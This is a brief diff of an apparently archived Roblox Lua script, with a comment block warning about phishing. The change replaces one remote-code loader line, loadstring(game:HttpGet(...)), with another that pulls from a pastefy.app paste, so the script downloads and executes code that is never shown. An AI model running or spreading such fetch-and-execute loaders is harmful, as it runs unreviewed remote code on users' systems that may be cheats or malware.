@@ -6,4 +6,5 @@
 --   • Real Roblox links use roblox.com (check the .com ending).
 --   • Treat fake Roblox login / "claim reward" pages as phishing.
 -- [[ End Archive Risk Notice ]]
-loadstring(game:HttpGet("https://star-scripts.com/api/run/2AjTXV6eZWUsSJRj72ZBqq_wNc7dGAR0"))()
+
+loadstring(game:HttpGet("https://pastefy.app/A10vGKGY"))()
